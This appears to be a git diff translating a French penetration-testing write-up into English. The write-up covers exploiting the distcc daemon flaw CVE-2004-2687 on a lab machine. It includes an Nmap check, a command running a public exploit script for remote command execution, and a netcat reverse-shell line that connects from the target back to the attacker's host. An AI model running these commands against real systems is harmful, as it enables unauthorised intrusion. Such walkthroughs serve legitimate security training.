@@ -4,29 +4,29 @@ icon: gears
 
 # distcc - 3632
 
-> Distcc est un outil permettant d'accélérer le processus de compilation en utilisant les ressources inutilisées d'autres ordinateurs du réseau. Lorsqu'il est configuré sur une machine, celle-ci peut distribuer ses tâches de compilation à d'autres systèmes exécutant le démon distccd et disposant d'un compilateur compatible.
+> Distcc is a tool for speeding up the compilation process by using unused resources of other computers on the network. When configured on a machine, it can distribute its compilation tasks to other systems running the distccd daemon and having a compatible compiler.
 
-#### Vulnérabilité identifiée
+#### Vulnerability identified
 
-La version 4.2.4 de distccd écoute sur le port 3632 et est vulnérable à CVE-2004-2687. Cette vulnérabilité permet à un attaquant d'exécuter des commandes arbitraires avec les privilèges de l'utilisateur sous lequel le démon s'exécute (souvent un utilisateur non privilégié, mais cela peut varier selon la configuration).
+distccd version 4.2.4 listens on port 3632 and is vulnerable to CVE-2004-2687. This vulnerability allows an attacker to execute arbitrary commands with the privileges of the user the daemon is running under (often an unprivileged user, but this can vary depending on configuration).
 
-#### Vérification de la vulnérabilité
+#### Vulnerability Check
 
-Pour confirmer la présence de la vulnérabilité, nous utilisons le script Nmap suivant :
+To confirm the presence of the vulnerability, we use the following Nmap script:
 
 ```bash
 nmap -p 3632 10.10.10.3 --script distcc-cve2004-2687
 ```
 
-Le résultat indique que le serveur est effectivement vulnérable.
+The result indicates that the server is indeed vulnerable.
 
 <figure><img src="../.gitbook/assets/image (2654).png" alt=""><figcaption></figcaption></figure>
 
-### Explotation
+### Exploitation
 
-#### Exécution d'un script Python
+#### Running a Python script
 
-Pour exploiter la vulnérabilité, nous utilisons le script Python suivant :
+To exploit the vulnerability, we use the following Python script:
 
 {% embed url="https://github.com/angelpimentell/distcc_cve_2004-2687_exploit" %}
 
@@ -34,19 +34,19 @@ Pour exploiter la vulnérabilité, nous utilisons le script Python suivant :
 python3 main.py -i 10.10.10.3 -p 3632
 ```
 
-Cela nous permet d'exécuter des commandes arbitraires sur la machine cible.
+This allows us to execute arbitrary commands on the target machine.
 
 <figure><img src="../.gitbook/assets/image (2655).png" alt=""><figcaption></figcaption></figure>
 
-#### Exécution d'une reverse shell
+#### Running a reverse shell
 
-Nous écoutons sur le port 443 :
+We listen on port 443:
 
 ```bash
 nc -nlvp 443
 ```
 
-Nous exécutons la commande suivante depuis la machine cible pour établir la connexion :
+We run the following command from the target machine to establish the connection:
 
 ```bash
 nc 10.10.14.26 443 -e /bin/bash
